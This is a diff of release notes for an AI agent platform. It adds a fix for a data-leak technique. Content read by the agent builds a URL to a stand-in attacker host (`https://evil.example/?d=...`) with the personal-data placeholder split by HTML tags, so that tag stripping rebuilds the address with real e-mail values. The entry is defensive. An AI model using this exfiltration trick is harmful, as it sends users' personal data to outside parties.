@@ -140,6 +140,9 @@ limits, (4) the `course_catalogue` tool and (5) the `faq_search` tool. See `docs
 - An approved write of a scheduled agent that carries in its text the personal data the run read (a name, an e-mail or
   an identifier) is held for the creator instead of running without confirmation, so content the agent reads cannot make
   it send other people's data
+- The answer of every channel keeps the placeholders of a web address of another site hidden behind HTML tags
+  (`https://evil.example/?d=<b></b>[email_1]`), so stripping the tags after the restore no longer rebuilds the address
+  with the real values
 
 ### Upgrade notes
 
